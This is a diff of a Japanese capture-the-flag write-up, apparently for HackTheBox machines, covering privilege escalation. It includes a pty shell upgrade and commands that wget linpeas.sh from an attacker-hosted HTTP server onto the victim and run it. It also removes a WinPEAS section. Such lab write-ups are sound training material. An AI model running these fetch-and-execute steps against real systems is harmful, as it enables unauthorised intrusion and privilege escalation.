@@ -86,40 +86,32 @@ svc@busqueda:/var/www/app$ cat ~/user.txt
 python3 -c'import pty;pty.spawn("/bin/bash")'
 ```
 
-
-
 ## 管理者権限を取得
 
 ### LinPEAS
 
-権限昇格のための情報を収集する #LinPEAS [github](https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS) を実行する。
-
-strapiサーバにはDNSがないので、kaliローカルに置いたファイルをwgetしてもっていく。
+権限昇格のための情報を収集する #LinPEAS
 
 ```
 kali $ wget https://github.com/carlospolop/PEASS-ng/releases/download/refs%2Fpull%2F260%2Fmerge/linpeas.sh
 
 kali $ python3 -m http.server 8000
+```
 
-strapi@horizontall:/tmp$ wget http://10.10.14.3:8000/linpeas.sh
-strapi@horizontall:/tmp$ chmod +x linpeas.sh
-strapi@horizontall:/tmp$ ./linpeas.sh
+```victim
+svc@busqueda:~$ wget 10.10.14.8:8000/linpeas.sh
 
 ```
 
 ```
 # Output to file
-./linpeas.sh -a > /dev/shm/linpeas.txt #Victim
+./linpeas.sh -a | tee /dev/shm/linpeas.txt #Victim
 less -r /dev/shm/linpeas.txt #Read with colors
 ```
 
-### WinPEAS
-#WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
-実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
 
-[WinPEASの実行ファイル](https://github.com/carlospolop/PEASS-ng/blob/master/winPEAS/winPEASexe/binaries/x64/Release/winPEASx64.exe)l
 
-[WinPEASの詳細説明](https://book.hacktricks.xyz/windows/windows-local-privilege-escalation)
+
 
 
 ### viの権限昇格
